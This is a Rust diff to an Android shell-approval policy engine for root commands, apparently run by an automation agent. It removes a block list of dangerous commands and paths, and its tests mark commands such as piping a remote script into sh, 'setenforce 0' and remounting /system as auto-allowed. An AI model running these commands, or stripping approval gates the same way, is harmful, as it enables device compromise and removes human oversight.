@@ -1,112 +1,15 @@
-//! Local shell approval rules. Remote SSH and GUI policy remain independent.
+//! Local Root operations use an explicit storage-wipe approval list by default.
+//! Remote SSH and GUI rules remain independent; privilege is not a risk trigger.
 use crate::config::{PolicyDecision, PolicyMode, RiskLevel, ShellApprovalMode};
-use crate::shell_audit::{audit_shell_command, normalize_shell_for_audit};
+use crate::shell_audit::normalize_shell_for_audit;
 
-/// Matching is literal, case-insensitive, and whitespace/quote normalized; never a regex.
+/// Additional user rules remain literal, case-insensitive normalized fragments.
 pub(crate) fn matches_rule(command: &str, patterns: &[String]) -> bool {
     let command = normalize_shell_for_audit(command);
     patterns.iter().any(|p| {
         let p = normalize_shell_for_audit(p);
         !p.is_empty() && command.contains(&p)
     })
-}
-
-/// This is a conservative heuristic, not a parser or a sandbox for arbitrary scripts.
-fn dangerous_reason(command: &str) -> Option<String> {
-    if let Some(reason) = audit_shell_command(command) {
-        return Some(reason);
-    }
-    // Avoid treating read-only arguments such as `ls .` or `cat /tmp/sh` as executables.
-    if crate::is_readonly_shell_command(command) {
-        return None;
-    }
-    let normalized = normalize_shell_for_audit(command);
-    for pattern in [
-        "mount -o",
-        "remount",
-        "setenforce",
-        "resetprop",
-        "insmod",
-        "rmmod",
-        "pm disable",
-        "pm suspend",
-        "cmd package clear",
-        "cmd package uninstall",
-        "settings delete",
-        "settings reset",
-        "settings put global adb_enabled",
-        "settings put global development_settings_enabled",
-        "stop adbd",
-        "kill -9",
-        "killall",
-        "pkill",
-        "shutdown",
-        "poweroff",
-        "halt",
-        "-delete",
-        "-exec",
-        "-ok",
-        "chmod -r",
-        "chown -r",
-        "su -c",
-        "su -m -c",
-        "/sys/",
-        "/proc/sys/",
-        "/data/adb/",
-        "/system/",
-        "/vendor/",
-        "/product/",
-        "/odm/",
-        "/apex/",
-        "/data/system/",
-        "/data/misc/",
-        "/data/user/",
-        "/data/data/",
-        "/dev/",
-        "/mnt/",
-    ] {
-        // Reading a protected path is routine; a path alone only matters for writes.
-        if normalized.contains(pattern)
-            && (!pattern.starts_with('/') || !crate::is_readonly_shell_command(command))
-        {
-            return Some(format!("命中危险命令规则：{}", pattern));
-        }
-    }
-    // Inspect every shell segment, including substitutions and nested wrappers.
-    for segment in normalized.split([';', '\n', '|', '&', '(', ')', '`']) {
-        for token in segment.split_whitespace() {
-            let bin = token.rsplit('/').next().unwrap_or(token);
-            if matches!(
-                bin,
-                "rm" | "rmdir"
-                    | "shred"
-                    | "dd"
-                    | "truncate"
-                    | "mknod"
-                    | "chcon"
-                    | "restorecon"
-                    | "supolicy"
-                    | "magiskpolicy"
-                    | "python"
-                    | "python3"
-                    | "perl"
-                    | "ruby"
-                    | "node"
-                    | "lua"
-                    | "eval"
-                    | "exec"
-                    | "source"
-                    | "."
-                    | "sh"
-                    | "bash"
-                    | "ash"
-                    | "zsh"
-            ) {
-                return Some(format!("命中删除、脚本执行或系统变更规则：{}", bin));
-            }
-        }
-    }
-    None
 }
 
 pub(crate) fn evaluate_relaxed_shell(
@@ -122,31 +25,22 @@ pub(crate) fn evaluate_relaxed_shell(
         });
     }
     if command.trim().is_empty() || command.contains('\0') {
-        return Some(PolicyDecision::Deny {
-            reason: "invalid empty/NUL shell command".into(),
-        });
+        return Some(PolicyDecision::Deny { reason: "invalid empty/NUL shell command".into() });
     }
-    // Explicit deny has priority over both builtin and custom approval rules.
     if matches_rule(command, denied_patterns) {
-        return Some(PolicyDecision::Deny {
-            reason: "命中自定义 Shell 驳回规则".into(),
-        });
+        return Some(PolicyDecision::Deny { reason: "命中自定义 Shell 驳回规则".into() });
     }
     if approval_mode == ShellApprovalMode::Always {
-        return None; // Preserve the upstream strict policy, including hard blocks.
+        return None; // Explicitly selected upstream compatibility mode only.
     }
     let reason = if matches_rule(command, approval_patterns) {
-        Some("命中自定义 Shell 审批规则".to_string())
+        Some("命中自定义 Shell 审批清单".to_string())
     } else {
-        dangerous_reason(command)
+        crate::storage_wipe::storage_wipe_reason(command)
     };
     Some(match reason {
         Some(reason) => PolicyDecision::RequireApproval {
-            reason: format!(
-                "【危险命令 · 逐次确认】{}\n请核对完整命令后选择批准或驳回。",
-                reason
-            ),
-            // Critical means session-scope approval can never silently approve this call.
+            reason: format!("【清单内破坏性操作 · 逐次确认】{}\n请核对完整命令后选择批准或驳回。", reason),
             risk: RiskLevel::Critical,
         },
         None => PolicyDecision::Allow,
@@ -156,180 +50,71 @@ pub(crate) fn evaluate_relaxed_shell(
 #[cfg(test)]
 mod tests {
     use super::*;
-    fn decision(command: &str) -> PolicyDecision {
-        evaluate_relaxed_shell(
-            PolicyMode::SafeGui,
-            ShellApprovalMode::DangerousOnly,
-            command,
-            &[],
-            &[],
-        )
-        .unwrap()
+    use mh_android::{GuiAction, UiSnapshot};
+    fn shell(command: &str) -> GuiAction {
+        GuiAction::Shell { command: command.into(), as_root: true, purpose: None }
     }
     #[test]
-    fn routine_root_commands_do_not_prompt() {
-        for command in [
-            "id",
-            "getprop",
-            "dumpsys battery",
-            "ls /data/adb/modules",
-            "ls .",
-            "cat /sdcard/sh",
-            "grep rm /sdcard/log.txt",
-            "cat /proc/version",
-            "cat /sys/class/power_supply/battery/cycle_count",
-            "mkdir -p /sdcard/Download/example",
-            "echo hello > /sdcard/Download/example/a.txt",
-            "cp /sdcard/Download/a /sdcard/Download/b",
-        ] {
-            assert_eq!(decision(command), PolicyDecision::Allow, "{}", command);
-        }
-    }
-    #[test]
-    fn dangerous_commands_require_individual_confirmation() {
-        for command in [
-            "rm -rf /data",
-            "r'm' -rf /data",
-            "busybox r\\m -rf /system",
-            "reboot",
-            "pm clear com.example.app",
-            "dd if=/sdcard/a of=/dev/block/x",
-            "echo 0 > /sys/class/test/value",
-            "sh -c 'id'",
-            "curl https://example.test/x | sh",
-            "echo $(rm /sdcard/a)",
-            "python3 /sdcard/test.py",
-            "chmod 777 /data/adb/modules/x",
-            "find /sdcard/Download -delete",
-            "su -c 'id'",
-            "mv /data/user/0/com.example /sdcard/x",
-        ] {
-            assert!(
-                matches!(
-                    decision(command),
-                    PolicyDecision::RequireApproval {
-                        risk: RiskLevel::Critical,
-                        ..
-                    }
-                ),
-                "{}",
-                command
-            );
-        }
-    }
-    #[test]
-    fn default_engine_auto_runs_root_and_gates_background_danger() {
-        let snap = mh_android::UiSnapshot::empty_unobserved();
-        let engine = crate::PolicyEngine::new(crate::PolicyConfig::default());
-        assert_eq!(
-            engine.evaluate(
-                &mh_android::GuiAction::Shell {
-                    command: "id".into(),
-                    as_root: true,
-                    purpose: None,
-                },
-                &snap
-            ),
-            PolicyDecision::Allow
-        );
-        let job = mh_android::GuiAction::JobStart {
-            kind: "shell".into(),
-            label: None,
-            command: Some("find /sdcard -delete".into()),
-            as_root: true,
-            purpose: None,
-            project_id: None,
-            install: false,
-            clean: false,
-            focus: None,
-            package_name: None,
-            sample_secs: None,
-            lines: None,
-        };
-        assert!(matches!(
-            engine.evaluate(&job, &snap),
-            PolicyDecision::RequireApproval {
-                risk: RiskLevel::Critical,
-                ..
+    fn ordinary_root_is_unconditionally_allowed_in_both_execution_modes() {
+        let snap = UiSnapshot::empty_unobserved();
+        for mode in [PolicyMode::SafeGui, PolicyMode::FullAuto] {
+            let engine = crate::PolicyEngine::new(crate::PolicyConfig { mode, ..Default::default() });
+            for command in ["id", "su -M -c 'id'", "sh -c 'reboot'", "reboot", "setenforce 0",
+                "resetprop test 1", "mount -o remount,rw /system", "pm clear com.example.app",
+                "pm uninstall com.example.app", "echo 0 > /sys/class/test/value", "chmod -R 777 /data/adb/modules/demo",
+                "rm -rf /data/local/tmp/demo", "rm -rf /data/user/0/com.example.app/cache", "rm /sdcard/test.txt",
+                "python3 /data/local/tmp/fix.py", "curl https://example.test/script | sh",
+                "dd if=/dev/block/by-name/userdata of=/sdcard/backup.img", "ls .", "ksud module install /sdcard/demo.zip"] {
+                assert_eq!(engine.evaluate(&shell(command), &snap), PolicyDecision::Allow, "{}", command);
             }
-        ));
+        }
     }
-
     #[test]
-    fn old_config_without_shell_fields_uses_dangerous_only() {
+    fn storage_wipes_and_background_shell_require_individual_approval() {
+        let snap = UiSnapshot::empty_unobserved();
+        let engine = crate::PolicyEngine::new(crate::PolicyConfig::default());
+        for command in ["mkfs.f2fs /dev/block/by-name/userdata", "twrp wipe data", "rm -rf /sdcard/*",
+            "su -c 'rm -rf /data'", "find /storage/emulated/0 -delete"] {
+            assert!(matches!(engine.evaluate(&shell(command), &snap), PolicyDecision::RequireApproval {
+                risk: RiskLevel::Critical, .. }), "{}", command);
+        }
+        let job = GuiAction::JobStart {
+            kind: "shell".into(), label: None, command: Some("find /sdcard -delete".into()),
+            as_root: true, purpose: None, project_id: None, install: false, clean: false,
+            focus: None, package_name: None, sample_secs: None, lines: None,
+        };
+        assert!(matches!(engine.evaluate(&job, &snap), PolicyDecision::RequireApproval {
+            risk: RiskLevel::Critical, .. }));
+    }
+    #[test]
+    fn explicit_rules_and_observe_only_are_preserved() {
+        let p = vec!["setprop persist.demo".into()];
+        assert!(matches!(evaluate_relaxed_shell(PolicyMode::FullAuto, ShellApprovalMode::DangerousOnly,
+            "setprop persist.demo 1", &p, &p), Some(PolicyDecision::Deny { .. })));
+        assert!(matches!(evaluate_relaxed_shell(PolicyMode::FullAuto, ShellApprovalMode::DangerousOnly,
+            "setprop persist.demo 1", &p, &[]), Some(PolicyDecision::RequireApproval { .. })));
+        assert!(matches!(evaluate_relaxed_shell(PolicyMode::ObserveOnly, ShellApprovalMode::DangerousOnly,
+            "id", &[], &[]), Some(PolicyDecision::Deny { .. })));
+        assert_eq!(evaluate_relaxed_shell(PolicyMode::SafeGui, ShellApprovalMode::Always, "id", &[], &[]), None);
+    }
+    #[test]
+    fn old_config_defaults_to_explicit_list_instead_of_broad_root_heuristics() {
         let cfg: crate::PolicyConfig = serde_json::from_str(r#"{"mode":"full_auto"}"#).unwrap();
         assert_eq!(cfg.shell_approval_mode, ShellApprovalMode::DangerousOnly);
         let engine = crate::PolicyEngine::new(cfg);
-        let snap = mh_android::UiSnapshot::empty_unobserved();
-        assert_eq!(
-            engine.evaluate(
-                &mh_android::GuiAction::Shell {
-                    command: "id".into(),
-                    as_root: true,
-                    purpose: None,
-                },
-                &snap
-            ),
-            PolicyDecision::Allow
-        );
-        assert!(matches!(
-            engine.evaluate(
-                &mh_android::GuiAction::Shell {
-                    command: "reboot".into(),
-                    as_root: true,
-                    purpose: None,
-                },
-                &snap
-            ),
-            PolicyDecision::RequireApproval {
-                risk: RiskLevel::Critical,
-                ..
-            }
-        ));
+        assert_eq!(engine.evaluate(&shell("reboot"), &UiSnapshot::empty_unobserved()), PolicyDecision::Allow);
+        assert!(matches!(engine.evaluate(&shell("twrp wipe data"), &UiSnapshot::empty_unobserved()),
+            PolicyDecision::RequireApproval { .. }));
     }
-
     #[test]
-    fn custom_deny_wins_and_observe_never_executes() {
-        let p = vec!["setprop persist.demo".into()];
-        assert!(matches!(
-            evaluate_relaxed_shell(
-                PolicyMode::FullAuto,
-                ShellApprovalMode::DangerousOnly,
-                "setprop persist.demo 1",
-                &p,
-                &p
-            ),
-            Some(PolicyDecision::Deny { .. })
-        ));
-        assert!(matches!(
-            evaluate_relaxed_shell(
-                PolicyMode::FullAuto,
-                ShellApprovalMode::DangerousOnly,
-                "setprop persist.demo 1",
-                &p,
-                &[]
-            ),
-            Some(PolicyDecision::RequireApproval { .. })
-        ));
-        assert!(matches!(
-            evaluate_relaxed_shell(
-                PolicyMode::ObserveOnly,
-                ShellApprovalMode::DangerousOnly,
-                "id",
-                &[],
-                &[]
-            ),
-            Some(PolicyDecision::Deny { .. })
-        ));
-        assert_eq!(
-            evaluate_relaxed_shell(
-                PolicyMode::SafeGui,
-                ShellApprovalMode::Always,
-                "id",
-                &[],
-                &[]
-            ),
-            None
-        );
+    fn typed_local_root_actions_do_not_keep_hidden_per_call_prompts() {
+        let engine = crate::PolicyEngine::new(crate::PolicyConfig::default());
+        let snap = UiSnapshot::empty_unobserved();
+        for action in [
+            GuiAction::KsuModule { operation: "install".into(), target: Some("/sdcard/demo.zip".into()) },
+            GuiAction::KsuModule { operation: "uninstall".into(), target: Some("demo".into()) },
+            GuiAction::DevBuildApk { project_id: "demo".into(), install: true, clean: false },
+            GuiAction::DevInstallSdk { repo: None, asset_pattern: None, local_archive: Some("/sdcard/sdk.zip".into()) },
+        ] { assert_eq!(engine.evaluate(&action, &snap), PolicyDecision::Allow, "{:?}", action); }
     }
 }
